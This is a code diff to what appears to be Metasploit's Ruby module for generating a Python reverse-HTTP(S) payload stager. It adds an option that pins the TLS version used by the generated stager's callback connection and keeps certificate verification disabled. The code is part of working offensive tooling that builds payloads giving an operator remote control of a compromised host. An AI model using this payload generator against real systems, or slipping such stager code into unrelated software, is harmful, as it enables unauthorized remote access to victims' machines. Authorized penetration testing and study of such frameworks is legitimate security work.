@@ -33,7 +33,8 @@ module Payload::Python::ReverseHttp
       user_agent:     ds['HttpUserAgent'],
       header_host:    ds['HttpHostHeader'],
       header_cookie:  ds['HttpCookie'],
-      header_referer: ds['HttpReferer']
+      header_referer: ds['HttpReferer'],
+      ssl_version:    ds['SSLVersion']
     })
     opts[:scheme] = 'http' if opts[:scheme].nil?
 
@@ -104,9 +105,19 @@ module Payload::Python::ReverseHttp
       # Context added to HTTPSHandler in 2.7.9 and 3.4.3
       cmd << "if (vi[0]==2 and vi>=(2,7,9)) or vi>=(3,4,3):\n"
       cmd << "\timport ssl\n"
-      cmd << "\tsc=ssl.SSLContext(ssl.PROTOCOL_SSLv23)\n"
-      cmd << "\tsc.check_hostname=False\n"
-      cmd << "\tsc.verify_mode=ssl.CERT_NONE\n"
+      python_version = Msf::Payload::Python::SSL_VERSIONS[opts[:ssl_version].to_s.upcase]
+      if python_version
+        cmd << "\tsc=ssl.SSLContext(getattr(ssl,'PROTOCOL_#{python_version}',getattr(ssl,'PROTOCOL_TLS_CLIENT',getattr(ssl,'PROTOCOL_TLS',ssl.PROTOCOL_SSLv23))))\n"
+        cmd << "\tsc.check_hostname=False\n"
+        cmd << "\tsc.verify_mode=ssl.CERT_NONE\n"
+        cmd << "\tif not hasattr(ssl,'PROTOCOL_#{python_version}'):\n"
+        cmd << "\t\tsc.minimum_version=getattr(ssl.TLSVersion,'#{python_version}')\n"
+        cmd << "\t\tsc.maximum_version=getattr(ssl.TLSVersion,'#{python_version}')\n"
+      else
+        cmd << "\tsc=ssl.SSLContext(ssl.PROTOCOL_SSLv23)\n"
+        cmd << "\tsc.check_hostname=False\n"
+        cmd << "\tsc.verify_mode=ssl.CERT_NONE\n"
+      end
       cmd << "\ths.append(ul.HTTPSHandler(0,sc))\n"
     end
 
